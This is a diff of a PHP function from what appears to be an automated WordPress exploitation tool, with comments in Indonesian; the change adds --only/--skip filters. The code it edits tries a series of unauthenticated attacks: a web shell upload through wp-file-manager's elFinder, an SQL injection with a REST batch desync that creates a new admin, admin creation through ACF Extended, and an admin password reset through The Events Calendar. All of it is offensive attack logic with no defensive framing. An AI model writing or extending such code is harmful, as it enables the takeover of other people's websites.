@@ -20,7 +20,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
 
     // 1) wp-file-manager (jalur unauth) — cek juga via file utama kalau readme.txt gak ada
     $wfm = wfm_check($h, $recon['plugins'] ?? []);
-    if (!empty($wfm['plugin'])) {
+    if (!empty($wfm['plugin']) && auto_slug_allowed('wp-file-manager', $opts)) {
         info('wp-file-manager terdeteksi' . (!empty($wfm['version']) ? ' v' . $wfm['version'] : '') . ' -> coba jalur elFinder (unauth)...');
         $url = try_elfinder($h, $uploadsUrl, $shellName);
         if ($url && verify_shell($h, $url)) {
@@ -93,6 +93,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
+        if (!auto_slug_allowed($m['slug'], $opts)) { dbg('skip ' . $m['slug'] . ' (--only/--skip)'); continue; }
         $ver = !empty($recon['plugins'][$m['slug']]['version']) ? ' v' . $recon['plugins'][$m['slug']]['version'] : '';
         info($m['slug'] . $ver . ' terdeteksi -> coba ' . $m['type'] . ' (unauth)...');
         $url = $m['fn']();
@@ -107,7 +108,9 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
     // 1b2) WP2Shell (CVE-2026-63030 + CVE-2026-60137): core unauth SQLi -> REST batch desync -> admin baru
     $w2sCreds = null;
     $wpVer = $recon['wp']['version'] ?? null;
-    if (w2s_version_affected($wpVer)) {
+    if (w2s_version_affected($wpVer) && !auto_slug_allowed('wp2shell', $opts)) {
+        dbg('skip wp2shell (--only/--skip)');
+    } elseif (w2s_version_affected($wpVer)) {
         info('WordPress ' . $wpVer . ' di rentang wp2shell (6.9.0-6.9.4 / 7.0.0-7.0.1) -> coba REST batch desync + SQLi...');
         if (!try_wp2shell($h, $w2sCreds)) {
             warn('jalur wp2shell gagal (butuh MySQL/MariaDB + object cache non-persistent + REST batch terbuka + post published)');
@@ -118,7 +121,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
 
     // 1c) ACF Extended (CVE-2025-13486): form[render] callable -> wp_insert_user = bikin admin baru tanpa login
     $acfeCreds = null;
-    if (isset($recon['plugins']['acf-extended'])) {
+    if (isset($recon['plugins']['acf-extended']) && auto_slug_allowed('acf-extended', $opts)) {
         $ver = $recon['plugins']['acf-extended']['version'] ?? null;
         info('acf-extended' . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba bikin admin unauth (CVE-2025-13486)...');
         if (!try_acfextended($h, $acfeCreds, $ver !== null && version_compare($ver, '0.9.1.1', '>'), $ver)) {
@@ -128,7 +131,7 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
 
     // 1d) The Events Calendar (CVE-2026-78006/78159): komentar event -> gadget/callable -> wp_update_user = reset password admin
     $tecCreds = null;
-    if (isset($recon['plugins']['the-events-calendar'])) {
+    if (isset($recon['plugins']['the-events-calendar']) && auto_slug_allowed('the-events-calendar', $opts)) {
         $ver = $recon['plugins']['the-events-calendar']['version'] ?? null;
         info('the-events-calendar' . ($ver ? ' v' . $ver : '') . ' terdeteksi -> coba reset admin unauth via komentar event...');
         $tecUsers = array_keys($recon['users'] ?? []);
